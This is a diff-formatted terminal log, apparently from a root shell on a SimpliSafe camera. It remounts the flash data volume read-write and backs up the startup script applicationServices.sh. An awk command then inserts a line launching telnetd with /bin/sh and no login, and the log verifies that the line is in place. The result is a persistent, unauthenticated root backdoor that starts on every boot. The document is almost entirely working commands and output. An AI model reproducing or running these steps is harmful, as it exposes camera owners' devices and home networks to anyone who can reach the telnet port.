@@ -1,0 +1,26 @@
+umount /mnt 2>&1; mount -t ubifs ubi0:data /mnt 2>/dev/null || mount -t ubif
+s ubi0_1 /mnt; echo rw_mounted
+[  466.303752] UBIFS: un-mount UBI device 0, volume 1
+[  466.316144] UBIFS: background thread "ubifs_bgt0_1" started, PID 58
+[  466.377231] UBIFS: mounted UBI device 0, volume 1, name "data"
+[  466.383094] UBIFS: LEB size: 126976 bytes (124 KiB), min./max. I/O unit sizes: 2048 bytes/2048 bytes
+[  466.392219] UBIFS: FS size: 62980096 bytes (60 MiB, 496 LEBs), journal size 9023488 bytes (8 MiB, 72 LEBs)
+[  466.401842] UBIFS: reserved for root: 0 bytes (0 KiB)
+[  466.406890] UBIFS: media format: w4/r0 (latest is w4/r0), UUID C1C92BB3-4921-42BA-81BB-267C5001A7A5, small LPT model
+rw_mounted
+/ # cp -p /mnt/simplisafe/camera/bin/applicationServices.sh /mnt/appsvc.sh.bak &
+& echo backup_ok || echo backup_FAIL
+backup_ok
+/ # awk '{print} /^set \+e/{print "/usr/sbin/telnetd -l /bin/sh &"}' /mnt/simpli
+safe/camera/bin/applicationServices.sh > /mnt/appsvc.tmp
+/ # echo ==HEAD==; head -5 /mnt/appsvc.tmp
+==HEAD==
+#!/bin/sh
+set +e
+/usr/sbin/telnetd -l /bin/sh &
+# export AM_ORYX_LOG_LEVEL=6
+# export AM_ORYX_LOG_TARGET=file:/var/log/oryx
+/ # echo ==COUNT==; grep -c telnetd /mnt/appsvc.tmp
+==COUNT==
+1
+/ # 
